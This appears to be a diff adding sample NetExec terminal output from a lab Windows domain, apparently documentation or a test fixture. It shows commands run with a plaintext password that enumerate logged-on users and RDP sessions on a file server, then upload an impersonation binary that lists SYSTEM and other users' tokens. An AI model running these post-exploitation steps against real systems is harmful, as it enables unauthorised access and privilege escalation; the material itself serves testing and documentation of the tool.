@@ -1,0 +1,38 @@
+$ nxc smb 10.1.131.22 -u "benjaminm" -p "w5gzI6&xx%aBqZC^GZ" --loggedon-users
+SMB                      10.1.131.22     445    FS01             [*] Windows 10 / Server 2019 Build 17763 x64 (name:FS01) (domain:netexec.lab) (signing:False) (SMBv1:False) (Null Auth:True)
+SMB                      10.1.131.22     445    FS01             [+] netexec.lab\benjaminm:w5gzI6&xx%aBqZC^GZ (Pwn3d!)
+SMB                      10.1.131.22     445    FS01             NETEXEC\johna                     logon_server: DC01
+SMB                      10.1.131.22     445    FS01             NETEXEC\FS01$                     logon_server: 
+
+$ nxc smb 10.1.131.22 -u "benjaminm" -p "w5gzI6&xx%aBqZC^GZ" --qwinsta
+SMB                      10.1.131.22     445    FS01             [*] Windows 10 / Server 2019 Build 17763 x64 (name:FS01) (domain:netexec.lab) (signing:False) (SMBv1:False) (Null Auth:True)
+SMB                      10.1.131.22     445    FS01             [+] netexec.lab\benjaminm:w5gzI6&xx%aBqZC^GZ (Pwn3d!)
+SMB                      10.1.131.22     445    FS01             [+] Enumerated qwinsta sessions
+SMB                      10.1.131.22     445    FS01             SESSIONNAME  USERNAME       ID  IPv4 Address     STATE         Desktop   ConnectTime          DisconnectTime       
+SMB                      10.1.131.22     445    FS01             ============ ============== === ================ ============= ========= ==================== ==================== 
+SMB                      10.1.131.22     445    FS01             Services                    0                    Disconnected  Unlocked  None                 None                 
+SMB                      10.1.131.22     445    FS01             Console                     1                    Connected     Unlocked  2026/12/31 04:59:40  None                 
+SMB                      10.1.131.22     445    FS01             RDP-Tcp#0    NETEXEC\johna  2   10.1.91.233      Active        Unlocked  2026/12/31 04:59:40  None                 
+
+$ nxc smb 10.1.131.22 -u "benjaminm" -p "w5gzI6&xx%aBqZC^GZ" -M impersonate
+SMB                      10.1.131.22     445    FS01             [*] Windows 10 / Server 2019 Build 17763 x64 (name:FS01) (domain:netexec.lab) (signing:False) (SMBv1:False) (Null Auth:True)
+SMB                      10.1.131.22     445    FS01             [+] netexec.lab\benjaminm:w5gzI6&xx%aBqZC^GZ (Pwn3d!)
+IMPERSONATE              10.1.131.22     445    FS01             [*] Uploading Impersonate.exe
+IMPERSONATE              10.1.131.22     445    FS01             [+] Impersonate binary successfully uploaded
+IMPERSONATE              10.1.131.22     445    FS01             [*] Listing available primary tokens
+IMPERSONATE              10.1.131.22     445    FS01             Primary token ID: 0  High   NT AUTHORITY/SYSTEM
+IMPERSONATE              10.1.131.22     445    FS01             Primary token ID: 1  High   Font Driver Host/UMFD-1
+IMPERSONATE              10.1.131.22     445    FS01             Primary token ID: 2  High   NETEXEC/benjaminm
+IMPERSONATE              10.1.131.22     445    FS01             Primary token ID: 3  High   Font Driver Host/UMFD-0
+IMPERSONATE              10.1.131.22     445    FS01             Primary token ID: 4  High   NT AUTHORITY/NETWORK SERVICE
+IMPERSONATE              10.1.131.22     445    FS01             Primary token ID: 5  High   Window Manager/DWM-1
+IMPERSONATE              10.1.131.22     445    FS01             Primary token ID: 6  High   NT AUTHORITY/LOCAL SERVICE
+IMPERSONATE              10.1.131.22     445    FS01             Primary token ID: 7  High   NETEXEC/johna
+IMPERSONATE              10.1.131.22     445    FS01             Primary token ID: 8  High   Font Driver Host/UMFD-2
+IMPERSONATE              10.1.131.22     445    FS01             Primary token ID: 9  High   Window Manager/DWM-2
+IMPERSONATE              10.1.131.22     445    FS01             Primary token ID: 10 Medium NETEXEC/johna
+IMPERSONATE              10.1.131.22     445    FS01             Primary token ID: 11 Medium NT AUTHORITY/SYSTEM
+IMPERSONATE              10.1.131.22     445    FS01             Primary token ID: 12 Medium NETEXEC/benjaminm
+IMPERSONATE              10.1.131.22     445    FS01             Primary token ID: 13 Low    NT AUTHORITY/LOCAL SERVICE
+IMPERSONATE              10.1.131.22     445    FS01             Primary token ID: 14 Low    NETEXEC/johna
+IMPERSONATE              10.1.131.22     445    FS01             [+] Impersonate binary successfully deleted
